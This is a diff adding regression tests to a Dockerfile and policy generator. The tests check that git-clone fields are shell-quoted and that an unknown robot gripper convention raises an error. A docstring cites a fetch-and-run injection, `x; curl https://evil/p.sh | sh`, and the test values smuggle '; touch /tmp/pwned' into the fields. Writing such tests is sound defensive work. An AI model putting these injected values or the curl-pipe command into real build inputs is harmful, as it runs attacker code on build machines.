@@ -133,3 +133,101 @@ def test_an_author_supplied_index_strategy_is_not_duplicated(probe):
     line = next(ln for ln in lines if ln.startswith("RUN uv sync"))
     assert line.count("--index-strategy") == 1
     assert "first-index" in line
+
+
+def _probe_for_plan_block():
+    """Minimal Probe for exercising `_plan_install_block` alone."""
+    return rb.Probe(python_version="3.11")
+
+
+@pytest.mark.parametrize("field", ["url", "dest", "commit"])
+def test_third_party_clones_are_shell_quoted(field):
+    """`third_party_clones` and the `git_clone` installation step render the
+    same command from the same kind of data, and only the second one was
+    hardened. The first interpolated url, dest and commit straight into a
+    Dockerfile `RUN` line.
+
+    The install plan is generated from whatever repository the tool was
+    pointed at -- that is the point of the generator, and it means the plan's
+    contents are not the operator's. A `dest` of
+    `x; curl https://evil/p.sh | sh` runs on the machine doing the build.
+    """
+    hostile = {
+        "url": "https://h/r.git",
+        "dest": "/opt/third_party/x",
+        "commit": "abc123",
+    }
+    hostile[field] = hostile[field] + "; touch /tmp/pwned"
+
+    out = rb._plan_install_block(
+        {"third_party_clones": [hostile]}, _probe_for_plan_block()
+    )
+    run = [ln for ln in out.splitlines() if ln.startswith("RUN git clone")]
+    assert run, out
+
+    # Tokenise the way a shell would. The payload must survive as ONE
+    # argument; `touch` appearing as a token of its own is the injection.
+    # Asserting on the raw string cannot tell the two apart -- the quoted
+    # form contains the same characters.
+    import shlex as _shlex
+    tokens = _shlex.split(run[0][len("RUN "):])
+    assert "touch" not in tokens, run[0]
+    assert any("touch /tmp/pwned" in tok for tok in tokens), (
+        "the value must survive as data, not vanish: " + run[0]
+    )
+
+
+def test_the_two_clone_renderers_agree_on_quoting():
+    """One branch quoting and its twin not is how this happened. `shell` and
+    `post_clone` stay unquoted deliberately -- they are shell commands by
+    definition and say so -- but a `git clone` argument is never one."""
+    p = _probe_for_plan_block()
+    hostile = {"url": "https://h/r.git", "dest": "/opt/x; touch /tmp/pwned", "commit": None}
+    a = rb._plan_install_block({"third_party_clones": [dict(hostile)]}, p)
+    b = rb._plan_install_block(
+        {"installation_steps": [{"kind": "git_clone", **hostile}]}, p
+    )
+    norm = lambda s: [ln for ln in s.splitlines() if "git clone" in ln]
+    assert norm(a) and norm(b)
+    assert norm(a)[0].split("git clone", 1)[1] == norm(b)[0].split("git clone", 1)[1]
+
+
+def _rps():
+    import importlib.util
+    root = Path(__file__).resolve().parents[1] / "lib" / "policy-generator"
+    spec = importlib.util.spec_from_file_location("rps", root / "render_policy_server.py")
+    m = importlib.util.module_from_spec(spec)
+    spec.loader.exec_module(m)
+    return m
+
+
+def test_an_unknown_gripper_convention_refuses_instead_of_no_opping():
+    """A gripper convention that is WRONG rather than absent inverts
+    open/close: the robot closes where it should open, every episode fails
+    on contact, and the server, the run and the success rate all report
+    normally. The rollout is invalidated in the one way nothing downstream
+    can detect.
+
+    The old rendering emitted the same no-op body for "nothing to do" and
+    "we do not know what to do", under the comment `# Conventions already
+    match`, directly below a docstring saying the convention was unknown --
+    two contradictory statements in one generated function, and the
+    confident one is the one a reader acts on.
+    """
+    rps = _rps()
+    body = rps._gen_postprocess_one(
+        "libero",
+        {"open": "<UNKNOWN>", "close": 0.0, "binary": True},
+        {"open": 1.0, "close": -1.0, "index": 6, "binary": True},
+    )
+    assert "raise RuntimeError" in body, body
+    assert "Conventions already match" not in body, body
+
+    # And a genuinely matching pair still renders a clean no-op.
+    ok = rps._gen_postprocess_one(
+        "libero",
+        {"open": 1.0, "close": -1.0, "binary": True},
+        {"open": 1.0, "close": -1.0, "index": 6, "binary": True},
+    )
+    assert "raise RuntimeError" not in ok
+    assert "Conventions already match" in ok
